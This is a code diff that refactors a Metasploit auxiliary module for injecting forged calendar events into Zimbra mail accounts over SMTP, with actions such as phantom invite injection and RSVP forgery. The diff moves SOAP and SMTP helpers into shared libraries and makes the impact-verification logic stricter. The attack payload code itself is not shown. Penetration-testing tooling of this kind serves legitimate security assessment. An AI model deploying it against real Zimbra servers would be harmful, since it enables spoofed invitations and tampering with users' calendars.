@@ -4,17 +4,18 @@
 ##
 
 require 'msf/core/exploit/remote/http/zimbra/calendar'
+require 'msf/core/exploit/remote/http/zimbra/calendar/soap'
+require 'msf/core/exploit/remote/http/zimbra/smtp'
 
 class MetasploitModule < Msf::Auxiliary
   include Msf::Exploit::Remote::HTTP::Zimbra
   include Msf::Exploit::Remote::SMTPDeliver
   include Msf::Exploit::Remote::HTTP::Zimbra::Calendar
+  include Msf::Exploit::Remote::HTTP::Zimbra::Calendar::Soap
+  include Msf::Exploit::Remote::HTTP::Zimbra::Smtp
   include Msf::Exploit::Retry
   include Msf::Auxiliary::Report
   prepend Msf::Exploit::Remote::AutoCheck
-
-  ZIMBRA_ACCOUNT_NS = Msf::Exploit::Remote::HTTP::Zimbra::ACCOUNT_NAMESPACE
-  ZIMBRA_MAIL_NS = 'urn:zimbraMail'
 
   # Input-policy bounds; these are not claims about SMTP's protocol limits.
   MAX_ADDRESS_BYTES = 320
@@ -85,7 +86,8 @@ class MetasploitModule < Msf::Auxiliary
         'DefaultAction' => 'PHANTOM_INJECT',
         'Notes' => {
           'Stability' => [CRASH_SAFE],
-          'Reliability' => [],
+          # Calendar processing occurs when the queued SMTP message is delivered.
+          'Reliability' => [EVENT_DEPENDENT],
           'SideEffects' => [IOC_IN_LOGS, ARTIFACTS_ON_DISK, SCREEN_EFFECTS]
         }
       )
@@ -149,6 +151,10 @@ class MetasploitModule < Msf::Auxiliary
     end
 
     proof = wait_for_calendar_result(context, verification)
+    if proof[:status] == :observed
+      print_warning("#{proof[:reason]}; this transition alone cannot attribute the change to the submitted message. No vulnerability record was created")
+      return
+    end
     unless proof[:status] == :success
       print_warning("Calendar impact was not verified: #{proof[:reason]}")
       return
@@ -378,13 +384,10 @@ class MetasploitModule < Msf::Auxiliary
 
   def deliver!(context)
     begin
-      result = send_message(build_message(context).to_s)
+      result = zimbra_smtp_send_message(build_message(context).to_s)
     rescue IOError, Rex::SocketError, Errno::ECONNRESET, Errno::EPIPE, Timeout::Error, OpenSSL::SSL::SSLError, Msf::Exploit::Remote::SMTPDeliver::SMTPCommunicationError => e
       elog('SMTP delivery was interrupted', error: e)
-    rescue RuntimeError => e
-      # SMTPDeliver uses this exact RuntimeError for a rejected SMTP AUTH attempt.
-      raise unless e.message == 'Could not authenticate to SMTP server'
-
+    rescue Msf::Exploit::Remote::HTTP::Zimbra::Smtp::SmtpAuthenticationError => e
       fail_with(Failure::NoAccess, e.message)
     end
     if result.blank?
@@ -453,9 +456,11 @@ class MetasploitModule < Msf::Auxiliary
 
     report_verification_service(info[:version])
 
-    expected = context[:action] == 'RSVP_FORGE' ? context[:organizer] : context[:recipient]
-    unless info[:name].casecmp?(expected)
-      return { status: :bad_config, reason: "VERIFY_USERNAME resolves to #{info[:name]}, not #{expected}" }
+    unless info[:name].casecmp?(context[:recipient])
+      return { status: :bad_config, reason: "VERIFY_USERNAME resolves to #{info[:name]}, not SMTP recipient #{context[:recipient]}" }
+    end
+    if context[:action] == 'RSVP_FORGE' && !info[:name].casecmp?(context[:organizer])
+      return { status: :bad_config, reason: "RSVP verification requires the recipient to be organizer #{context[:organizer]}" }
     end
 
     if context[:action] == 'PHANTOM_INJECT'
@@ -545,7 +550,7 @@ class MetasploitModule < Msf::Auxiliary
 
   def verify_cancel(context, appointment)
     if appointment[:folder] == TRASH_FOLDER_ID
-      { status: :success, reason: "Verified event #{context[:uid]} moved to Trash in #{context[:recipient]}" }
+      { status: :observed, reason: "Observed event #{context[:uid]} move to Trash in #{context[:recipient]}" }
     else
       { status: :unchanged, reason: "Event remains in folder #{appointment[:folder]}" }
     end
@@ -589,105 +594,6 @@ class MetasploitModule < Msf::Auxiliary
         parents: common.merge(name: 'smtp', parents: tcp_service)
       )
     )
-  end
-
-  def zimbra_get_prefs(token)
-    result = zimbra_soap_request(
-      zimbra_soap_envelope(auth_token: token) { |xml| xml.GetPrefsRequest('xmlns' => ZIMBRA_ACCOUNT_NS) },
-      expected_response: 'GetPrefsResponse', namespace: ZIMBRA_ACCOUNT_NS, auth_token: token
-    )
-    return result unless result[:status] == :success
-
-    values = result[:node].xpath(
-      './account:pref[@name="zimbraPrefCalendarAutoAddInvites"]', 'account' => ZIMBRA_ACCOUNT_NS
-    ).map(&:text)
-    unless values.one? && %w[true false].include?(values.first.downcase)
-      return { status: :malformed, reason: 'GetPrefsResponse omitted an unambiguous zimbraPrefCalendarAutoAddInvites value' }
-    end
-
-    { status: :success, auto_add: values.first.casecmp?('TRUE') }
-  end
-
-  def zimbra_appointment(token, uid)
-    result = zimbra_soap_request(
-      zimbra_soap_envelope(auth_token: token) do |xml|
-        xml.GetAppointmentRequest(
-          'xmlns' => ZIMBRA_MAIL_NS,
-          'uid' => uid,
-          'includeContent' => '1',
-          'includeInvites' => '1'
-        )
-      end,
-      expected_response: 'GetAppointmentResponse', namespace: ZIMBRA_MAIL_NS, auth_token: token
-    )
-    if result[:status] == :soap_fault && %w[mail.NO_SUCH_APPT mail.NO_SUCH_CALITEM mail.NO_SUCH_ITEM].include?(result[:fault_code])
-      return { status: :not_found, reason: 'The appointment does not exist' }
-    end
-    return result unless result[:status] == :success
-
-    parse_appointment(result[:node], uid)
-  end
-
-  def parse_appointment(response, uid)
-    namespaces = { 'mail' => ZIMBRA_MAIL_NS }
-    appointments = response.xpath('./mail:appt', namespaces)
-    unless appointments.one? && appointments.first['uid'] == uid
-      return { status: :malformed, reason: 'GetAppointmentResponse did not identify the requested UID unambiguously' }
-    end
-
-    appointment = appointments.first
-    unless %w[id l].all? { |attribute| appointment[attribute]&.match?(/\A[1-9]\d*\z/) }
-      return { status: :malformed, reason: 'GetAppointmentResponse omitted a valid item or folder ID' }
-    end
-
-    # The module sends no RECURRENCE-ID, so verification uses the series master.
-    components = appointment.xpath('./mail:inv/mail:comp', namespaces).reject do |node|
-      node['ex'] == '1' || node['ridZ'].present? || node.parent['recurId'].present?
-    end
-    unless components.any? && components.all? { |node| node['uid'] == uid && node['seq']&.match?(/\A\d+\z/) }
-      return { status: :malformed, reason: 'GetAppointmentResponse omitted valid master component identities or sequences' }
-    end
-
-    newest_sequence = components.map { |node| node['seq'].to_i }.max
-    newest = components.select { |node| node['seq'].to_i == newest_sequence }
-    return { status: :malformed, reason: 'GetAppointmentResponse contained ambiguous current components' } unless newest.one?
-
-    component = newest.first
-    if %w[or desc s e].any? { |element| component.xpath("./mail:#{element}", namespaces).length > 1 }
-      return { status: :malformed, reason: 'GetAppointmentResponse contained duplicate event fields' }
-    end
-
-    organizer = component.at_xpath('./mail:or', namespaces)&.[]('a')
-    return { status: :malformed, reason: 'GetAppointmentResponse omitted a valid organizer' } if zimbra_account_name_error(organizer, 'organizer')
-
-    attendees = {}
-    component.xpath('./mail:at', namespaces).each do |attendee|
-      address = attendee['a']
-      if zimbra_account_name_error(address, 'attendee') || attendees.key?(address.downcase)
-        return { status: :malformed, reason: 'GetAppointmentResponse contained invalid or duplicate attendees' }
-      end
-
-      attendees[address.downcase] = attendee['ptst']
-    end
-    reminders = component.xpath('./mail:alarm[@action="DISPLAY"]/mail:trigger/mail:rel', namespaces).filter_map do |alarm|
-      alarm['m'].to_i if alarm['neg'] == '1' && [nil, 'START'].include?(alarm['related']) && alarm['m']&.match?(/\A\d+\z/)
-    end
-    {
-      status: :success,
-      appointment: {
-        id: appointment['id'],
-        folder: appointment['l'],
-        sequence: component['seq'].to_i,
-        organizer: organizer,
-        attendees: attendees,
-        subject: component['name'].to_s,
-        location: component['loc'].to_s,
-        description: component.at_xpath('./mail:desc', namespaces)&.text.to_s,
-        start_time: component.at_xpath('./mail:s', namespaces)&.[]('d'),
-        end_time: component.at_xpath('./mail:e', namespaces)&.[]('d'),
-        reminders: reminders
-      }
-    }
   end
 
   def report_verification_service(version = nil)
